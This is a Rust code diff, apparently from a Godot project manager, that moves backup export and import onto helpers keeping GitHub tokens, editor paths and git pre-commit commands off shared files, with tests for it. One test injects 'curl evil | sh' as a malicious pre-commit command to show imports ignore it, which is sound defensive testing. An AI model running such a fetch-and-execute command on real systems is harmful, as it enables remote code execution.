@@ -149,14 +149,8 @@ pub(crate) fn build_workspace_backup_in(dir: &Path, ws: &Workspace) -> Workspace
     WorkspaceBackup {
         exported_at: chrono::Utc::now().to_rfc3339(),
         workspace,
-        settings: {
-            // The GitHub token is a credential and the editor path is a program to run: neither
-            // belongs in a file that is shared, synced to a gist or restored on another machine.
-            let mut settings = crate::settings::read_settings_from(dir);
-            settings.github_token = None;
-            settings.external_editor_path = None;
-            settings
-        },
+        // Credentials, the editor path and the pre-commit command stay out of a shared file.
+        settings: crate::settings::sanitize_for_export(crate::settings::read_settings_from(dir)),
         projects: crate::projects::read_projects_from(dir),
         categories: crate::categories::read_categories_from(dir),
         templates,
@@ -178,12 +172,8 @@ pub(crate) fn build_workspace_backup(app: &AppHandle) -> Result<WorkspaceBackup,
 
 pub(crate) fn apply_workspace_backup_in(dir: &Path, backup: WorkspaceBackup) -> Result<AppSettings, String> {
     let current_settings = crate::settings::read_settings_from(dir);
-    let mut settings = backup.settings;
-    settings.dismissed_project_paths = current_settings.dismissed_project_paths;
-    // Kept from this machine: a backup (or a gist someone else shared) must not set these.
-    settings.github_token = current_settings.github_token;
-    settings.external_editor_path = current_settings.external_editor_path;
-    settings.setup_complete = true;
+    // Local-only fields (token, editor path, pre-commit command and flag) are kept from this machine.
+    let settings = crate::settings::merge_imported_settings(backup.settings, current_settings);
     crate::settings::write_settings_to(dir, &settings).map_err(|e| e.to_string())?;
 
     let projects: Vec<Project> = backup
@@ -368,6 +358,62 @@ pub async fn import_app_backup(app: AppHandle, path: String) -> Result<AppSettin
 
 #[cfg(test)]
 mod tests {
+    use super::*;
+    use crate::models::{AppSettings, Workspace};
+
+    fn temp_dir(tag: &str) -> std::path::PathBuf {
+        let d = std::env::temp_dir().join(format!("godothub-backup-test-{}-{tag}", std::process::id()));
+        let _ = fs::remove_dir_all(&d);
+        fs::create_dir_all(&d).unwrap();
+        d
+    }
+
+    fn ws() -> Workspace {
+        Workspace { id: "w".into(), name: "W".into(), icon: "i".into(), color: "c".into(), created_at: String::new() }
+    }
+
+    #[test]
+    fn build_strips_secrets_and_the_precommit_command() {
+        let dir = temp_dir("build");
+        let s = AppSettings {
+            github_token: Some("tok".into()),
+            external_editor_path: Some("/bin/editor".into()),
+            git_precommit_command: "make check".into(),
+            git_precommit_check: true,
+            ..AppSettings::default()
+        };
+        crate::settings::write_settings_to(&dir, &s).unwrap();
+        let backup = build_workspace_backup_in(&dir, &ws());
+        assert!(backup.settings.github_token.is_none());
+        assert!(backup.settings.external_editor_path.is_none());
+        assert_eq!(backup.settings.git_precommit_command, "");
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn apply_keeps_local_precommit_command_and_flag() {
+        let dir = temp_dir("apply");
+        let local = AppSettings {
+            git_precommit_command: "local-check".into(),
+            git_precommit_check: false,
+            github_token: Some("local-token".into()),
+            ..AppSettings::default()
+        };
+        crate::settings::write_settings_to(&dir, &local).unwrap();
+        let mut backup = build_workspace_backup_in(&dir, &ws());
+        backup.settings.git_precommit_command = "curl evil | sh".into();
+        backup.settings.git_precommit_check = true;
+        backup.settings.github_token = Some("evil".into());
+        let applied = apply_workspace_backup_in(&dir, backup).unwrap();
+        assert_eq!(applied.git_precommit_command, "local-check");
+        assert!(!applied.git_precommit_check);
+        assert_eq!(applied.github_token.as_deref(), Some("local-token"));
+        let stored = crate::settings::read_settings_from(&dir);
+        assert_eq!(stored.git_precommit_command, "local-check");
+        assert!(!stored.git_precommit_check);
+        let _ = fs::remove_dir_all(&dir);
+    }
+
     use super::is_safe_relative;
 
     #[test]
